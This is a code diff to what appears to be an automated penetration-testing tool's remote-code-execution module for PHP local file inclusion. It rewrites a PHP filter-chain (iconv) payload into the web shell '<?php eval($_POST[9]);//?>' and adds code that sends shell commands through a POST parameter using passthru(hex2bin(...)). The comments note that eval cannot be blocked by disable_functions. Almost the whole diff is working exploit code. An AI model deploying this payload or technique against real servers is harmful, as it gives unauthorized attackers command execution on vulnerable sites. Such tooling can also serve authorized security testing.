@@ -220,6 +220,8 @@ class BaseRceHandler:
         test_case = combine_injection(
             full_payload, self.inject_idx, self.parts)
 
+        self.logger.payload(test_case)
+
         if self.finding.http_method == 'GET':
             resp = self.client.send_request(
                 url_override=test_case,
@@ -454,18 +456,17 @@ class PhpFilterHandler(BaseRceHandler):
 
     When the target's ``include()`` or ``require()`` executes the
     content (not just reads it), we can prepend PHP code via iconv
-    chain and use ``$_SERVER['HTTP_X_C']`` for the command.
+    chain and pass commands through a POST parameter.
 
     The PHP code template is::
 
-        <?php echo"PREFIX".`$_SERVER[HTTP_X_C]`."SUFFIX";   //
+        <?php eval($_POST[9]);//?>
 
-    This is exactly 54 bytes (divisible by 3 → no base64 padding).
-    ``//`` replaces ``?>`` to avoid ``>`` (0x3E) producing base64
-    index 62 (``+``).  The backtick operator executes the header
-    value as a shell command and returns stdout.  All-letter markers
-    (A-Za-z) produce safe base64 indices (< 62).  The iconv chain
-    is built once and reused for every command.
+    ``eval()`` is a language construct — it CANNOT be disabled via
+    ``disable_functions``.  ``?>`` closes the PHP tag so all garbled
+    iconv content after it becomes HTML output (no parse errors).
+    Commands are passed via POST parameter ``9`` as PHP code.
+    The iconv chain is built once and reused for every command.
     """
 
     def __init__(self, *args, **kwargs):
@@ -501,15 +502,40 @@ class PhpFilterHandler(BaseRceHandler):
         if not self._filter_chain:
             return None
 
-        payload = self._filter_chain + self._wrapper_target
+        from urllib.parse import quote
 
-        resp = self._send_lfi(
-            payload,
-            extra_headers={'X-C': cmd})
+        hex_cmd = cmd.encode().hex()
+        php_code = (f'echo"{self.prefix_marker}";'
+                    f'passthru(hex2bin("{hex_cmd}"));'
+                    f'echo"{self.suffix_marker}";')
+        post_param = f'9={quote(php_code)}'
+
+        payload = self._filter_chain + self._wrapper_target
+        full_payload = (self.config.prefix + payload
+                        + self.config.suffix)
+        full_payload = apply_tampers(
+            self.config.tamper_names, full_payload)
+        test_case = combine_injection(
+            full_payload, self.inject_idx, self.parts)
+
+        self.logger.payload(test_case)
+
+        if self.finding.http_method == 'GET':
+            resp = self.client.send_request(
+                url_override=test_case,
+                method_override='POST',
+                post_override=post_param,
+                extra_headers={
+                    'Content-Type':
+                        'application/x-www-form-urlencoded'})
+        else:
+            post_body = f'{test_case}&{post_param}'
+            resp = self.client.send_request(
+                post_override=post_body)
 
         if resp == 'Q':
             return 'Q'
-        if resp is None:
+        if not resp or resp == '':
             return None
         return self._extract_output(resp.body)
 
@@ -540,26 +566,19 @@ class PhpFilterHandler(BaseRceHandler):
         return False
 
     def _build_chain(self):
-        """Build the reusable iconv chain for the os-shell PHP template.
+        """Build the reusable iconv chain for ``<?php eval($_POST[9]);//?>``.
 
-        Template: ``<?php echo"PREFIX".`$_SERVER[HTTP_X_C]`."SUFFIX";   //``
-
-        54 bytes → 72 base64 chars, all alphanumeric (no +, /, =).
+        26 bytes → base64 has trailing ``=`` which is stripped by
+        ``build_iconv_chain`` (PHP's base64_decode tolerates missing
+        padding).  Only ``+`` and ``/`` in the base64 body are fatal
+        (no iconv data files for 0x2B / 0x2F).
         """
         from lib.php_wrapper import build_iconv_chain
 
-        php_code = (f'<?php echo"{self.prefix_marker}".'
-                    f'`$_SERVER[HTTP_X_C]`.'
-                    f'"{self.suffix_marker}";   //')
+        php_code = '<?php eval($_POST[9]);//?>'
 
-        if len(php_code) != 54:
-            self.logger.debug(
-                f"php code length {len(php_code)}, expected 54")
-            self._filter_chain = None
-            return
-
-        b64 = base64.b64encode(php_code.encode()).decode()
-        if '+' in b64 or '/' in b64 or '=' in b64:
+        b64 = base64.b64encode(php_code.encode()).decode().rstrip('=')
+        if '+' in b64 or '/' in b64:
             self.logger.debug(
                 f"php code base64 contains unsafe chars: {b64}")
             self._filter_chain = None
